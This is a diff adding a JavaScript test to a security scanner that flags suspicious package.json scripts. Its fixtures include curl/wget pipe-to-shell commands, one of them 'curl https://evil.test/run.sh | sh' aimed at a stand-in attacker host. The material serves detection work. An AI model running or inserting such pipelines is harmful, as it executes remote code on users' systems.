@@ -317,6 +317,41 @@ test("keeps critical severity when one script mixes a quoted example with an exe
 	assert.equal(scriptFindings[0].detail.includes("example.com"), false);
 });
 
+test("handles multiple quoted echo/printf literals followed by an executable pipeline without losing critical severity", (t) => {
+	const cwd = makeTempDir(t);
+	const repeatedEchos = Array.from(
+		{ length: 20 },
+		(_, idx) => `echo "example ${idx}: curl https://example.com/${idx}.sh | sh"`,
+	).join(" && ");
+	writeFileSync(
+		join(cwd, "package.json"),
+		JSON.stringify({
+			name: "multi-echo-pipeline-repo",
+			scripts: {
+				manyEchoesAndPipe: `${repeatedEchos} && printf '%s\\n' 'wget https://example.com/p.sh | bash' && curl https://evil.test/run.sh | sh`,
+				manyEchoesOnly: `${repeatedEchos} && printf '%s\\n' 'wget https://example.com/p.sh | bash'`,
+			},
+		}),
+	);
+
+	const report = auditHarnessSecurity({ cwd });
+	assert.equal(report.exitCode, 2);
+	const pipeFindings = report.findings.filter(
+		(f) => f.category === "suspicious-script" && f.detail.includes('"manyEchoesAndPipe"'),
+	);
+	assert.equal(pipeFindings.length, 1);
+	assert.equal(pipeFindings[0].severity, "critical");
+	assert.equal("confidence" in pipeFindings[0], false);
+	assert.equal(pipeFindings[0].detail.includes("evil.test"), false);
+
+	const echoOnlyFindings = report.findings.filter(
+		(f) => f.category === "suspicious-script" && f.detail.includes('"manyEchoesOnly"'),
+	);
+	assert.equal(echoOnlyFindings.length, 1);
+	assert.equal(echoOnlyFindings[0].severity, "info");
+	assert.equal(echoOnlyFindings[0].confidence, "advisory");
+});
+
 test("detects outbound-only credential literal shapes in markdown files", (t) => {
 	const cwd = makeTempDir(t);
 	const fakeGoogleKey = `AIza${"0123456789abcdefABCDEF0123456789abc"}`;
